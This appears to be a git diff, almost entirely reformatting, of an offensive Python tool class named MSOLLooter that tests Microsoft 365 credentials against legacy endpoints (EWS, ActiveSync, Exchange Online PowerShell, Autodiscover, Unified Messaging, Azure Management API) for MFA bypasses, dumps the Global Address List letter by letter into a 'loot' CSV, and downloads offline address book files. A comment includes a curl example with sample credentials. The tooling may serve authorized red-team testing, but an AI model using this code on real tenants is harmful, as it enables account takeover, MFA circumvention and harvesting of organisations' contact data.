@@ -109,9 +109,7 @@ class MSOLLooter(Looter):
 
     def test_ews(self, username, password):
         url = "https://outlook.office365.com/EWS/Exchange.asmx"
-        log.info(
-            f"Testing Exchange Web Services (EWS) MFA bypass for {username} ({url})"
-        )
+        log.info(f"Testing Exchange Web Services (EWS) MFA bypass for {username} ({url})")
         import csv
         import string
         import datetime
@@ -123,9 +121,7 @@ class MSOLLooter(Looter):
         # curl -v -H 'Content-Type: text/xml' https://outlook.office365.com/EWS/Exchange.asmx --user "BOB@EVILCORP.COM:Password123" --data-binary $'<?xml version=\'1.0\' encoding=\'utf-8\'?>\x0a<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:m=\"http://schemas.microsoft.com/exchange/services/2006/messages\" xmlns:t=\"http://schemas.microsoft.com/exchange/services/2006/types\"><s:Header><t:RequestServerVersion Version=\"Exchange2019\"/></s:Header><s:Body><m:ResolveNames ReturnFullContactData=\"false\"><m:UnresolvedEntry>BOB@EVILCORP.COM</m:UnresolvedEntry></m:ResolveNames></s:Body></s:Envelope>'
         try:
             credentials = exchangelib.Credentials(username, password)
-            config = exchangelib.Configuration(
-                service_endpoint=url, credentials=credentials
-            )
+            config = exchangelib.Configuration(service_endpoint=url, credentials=credentials)
             account = exchangelib.Account(
                 primary_smtp_address=username,
                 config=config,
@@ -137,24 +133,19 @@ class MSOLLooter(Looter):
             try:
                 found = set()
                 domain = username.split("@")[-1]
-                filename = self.loot_dir / (
-                    datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
-                    + f"_{domain}_gal.csv"
-                )
-                log.success(f"Attempting to dump Global Address List")
+                filename = self.loot_dir / (datetime.datetime.now().strftime("%Y%m%d_%H%M%S") + f"_{domain}_gal.csv")
+                log.success("Attempting to dump Global Address List")
                 with open(str(filename), "a", newline="") as f:
                     c = csv.DictWriter(f, fieldnames=["Name", "Email"])
                     c.writeheader()
                     for i in list(string.ascii_lowercase):
-                        results = account.protocol.resolve_names(
-                            [i], return_full_contact_data=True
-                        )
+                        results = account.protocol.resolve_names([i], return_full_contact_data=True)
                         for result in results:
                             if type(result) not in (ErrorNameResolutionNoResults,):
                                 mailbox, contact = result
                                 name = str(getattr(mailbox, "name", ""))
                                 email = str(getattr(mailbox, "email_address", ""))
-                                if not (name, email) in found:
+                                if (name, email) not in found:
                                     found.add((name, email))
                                     log.success(f"Contact looted: {name} - {email}")
                                     c.writerow({"Name": name, "Email": email})
@@ -176,9 +167,7 @@ class MSOLLooter(Looter):
 
         finally:
             if contacts_retrieved > 0:
-                log.success(
-                    f"Successfully wrote {contacts_retrieved:,} emails to {filename}"
-                )
+                log.success(f"Successfully wrote {contacts_retrieved:,} emails to {filename}")
 
     def test_eas(self, username, password):
         success = False
@@ -191,9 +180,7 @@ class MSOLLooter(Looter):
             response_headers = dict(getattr(response, "headers", {}))
 
         if getattr(response, "status_code", 0) == 200:
-            log.success(
-                f"MFA bypass (Exchange ActiveSync) enabled for {username}! ({url})"
-            )
+            log.success(f"MFA bypass (Exchange ActiveSync) enabled for {username}! ({url})")
             success = True
 
         if success and response_headers:
@@ -211,9 +198,7 @@ class MSOLLooter(Looter):
             response = request("OPTIONS", url, auth=HTTPBasicAuth(username, password))
 
         if getattr(response, "status_code", 0) == 200:
-            log.success(
-                f"MFA bypass (Exchange Online Powershell) enabled for {username} ({url})!"
-            )
+            log.success(f"MFA bypass (Exchange Online Powershell) enabled for {username} ({url})!")
             success = True
 
         return success
@@ -235,9 +220,7 @@ class MSOLLooter(Looter):
             )
 
             if getattr(response, "status_code", 0) == 200:
-                log.success(
-                    f"MFA bypass (Autodiscover) enabled for {username}! ({url})"
-                )
+                log.success(f"MFA bypass (Autodiscover) enabled for {username}! ({url})")
                 log.success(highlight_xml(response.content))
                 success = True
 
@@ -266,17 +249,13 @@ class MSOLLooter(Looter):
                             lzx_file = self.loot_dir / lzx_url.split("/")[-1]
                             log.success(f"Downloading LZX for {username} to {lzx_file}")
                             try:
-                                download_file(
-                                    lzx_url, str(lzx_file), verify=False, auth=auth
-                                )
+                                download_file(lzx_url, str(lzx_file), verify=False, auth=auth)
                                 log.success(
                                     "Successfully downloaded LZX file. See README for instructions on how to extract data."
                                 )
                                 lzx_found = True
                             except Exception as e:
-                                log.warning(
-                                    f"Failed to retrieve LZX file at {lzx_url}: {e}"
-                                )
+                                log.warning(f"Failed to retrieve LZX file at {lzx_url}: {e}")
                     if not lzx_found:
                         log.warning(f"No LZX link found for {username}")
 
@@ -289,9 +268,7 @@ class MSOLLooter(Looter):
 
                     log.error(traceback.format_exc())
                 else:
-                    log.error(
-                        f"Encountered error while checking for OAB (-v to debug): {e}"
-                    )
+                    log.error(f"Encountered error while checking for OAB (-v to debug): {e}")
 
         except Exception as e:
             if log.level <= logging.DEBUG:
@@ -299,9 +276,7 @@ class MSOLLooter(Looter):
 
                 log.error(traceback.format_exc())
             else:
-                log.error(
-                    f"Encountered error while checking Autodiscover (-v to debug): {e}"
-                )
+                log.error(f"Encountered error while checking Autodiscover (-v to debug): {e}")
 
         return success
 
@@ -337,13 +312,9 @@ class MSOLLooter(Looter):
 
             valid, exists, locked, msg = MSOL.check_response(None, response)
             if valid:
-                log.success(
-                    f"{username} can authenticate to the Azure Service Management API - {msg}"
-                )
+                log.success(f"{username} can authenticate to the Azure Service Management API - {msg}")
             else:
-                log.warning(
-                    f"{username} cannot authenticate to the Azure Service Management API - {msg}"
-                )
+                log.warning(f"{username} cannot authenticate to the Azure Service Management API - {msg}")
 
             if getattr(response, "status_code", 0) == 200:
                 log.success(
@@ -359,9 +330,7 @@ class MSOLLooter(Looter):
 
                 log.error(traceback.format_exc())
             else:
-                log.error(
-                    f"Encountered error while checking Azure Management API (-v to debug): {e}"
-                )
+                log.error(f"Encountered error while checking Azure Management API (-v to debug): {e}")
 
         return success
 
@@ -386,12 +355,8 @@ class MSOLLooter(Looter):
             )
             response_headers = dict(getattr(response, "headers", {}))
 
-            if getattr(
-                response, "status_code", 0
-            ) != 401 and "text/xml" in response_headers.get("Content-Type"):
-                log.success(
-                    f"MFA bypass (Unified Messaging) enabled for {username}! ({url})"
-                )
+            if getattr(response, "status_code", 0) != 401 and "text/xml" in response_headers.get("Content-Type"):
+                log.success(f"MFA bypass (Unified Messaging) enabled for {username}! ({url})")
                 log.debug(highlight_xml(response.content))
                 success = True
 
@@ -401,8 +366,6 @@ class MSOLLooter(Looter):
 
                 log.error(traceback.format_exc())
             else:
-                log.error(
-                    f"Encountered error while checking Unified Messaging (-v to debug): {e}"
-                )
+                log.error(f"Encountered error while checking Unified Messaging (-v to debug): {e}")
 
         return success
